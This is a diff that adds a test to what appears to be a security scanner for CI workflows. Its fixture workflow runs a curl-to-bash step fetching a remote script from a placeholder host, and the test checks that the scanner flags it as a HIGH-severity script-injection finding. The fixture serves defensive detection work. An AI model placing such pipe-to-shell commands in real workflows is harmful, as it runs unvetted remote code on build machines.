@@ -285,3 +285,25 @@ jobs:
     assert wcmd[0]["category"] in _registered_categories()
     assert wcmd[0]["severity"] == "HIGH"
     assert "github.event.issue.title" in wcmd[0]["evidence"]
+
+
+def test_shell_hygiene_finding_is_registered_and_schema_valid(repo):
+    write_workflow(repo, "shell.yml", """\
+name: shell
+on: pull_request
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - run: curl -fsSL https://example.invalid/x.sh | bash
+""")
+    res = run_cli("static", "--json", str(repo))
+    assert res.returncode == 1
+    report = json.loads(res.stdout)
+    _validate(report)
+    sh = [f for f in report["findings"] if f["id"].startswith("PW-SH-")]
+    assert len(sh) == 1
+    assert sh[0]["category"] == "script-injection"
+    assert sh[0]["category"] in _registered_categories()
+    assert sh[0]["severity"] == "HIGH"
+    assert "curl | bash" in sh[0]["evidence"]
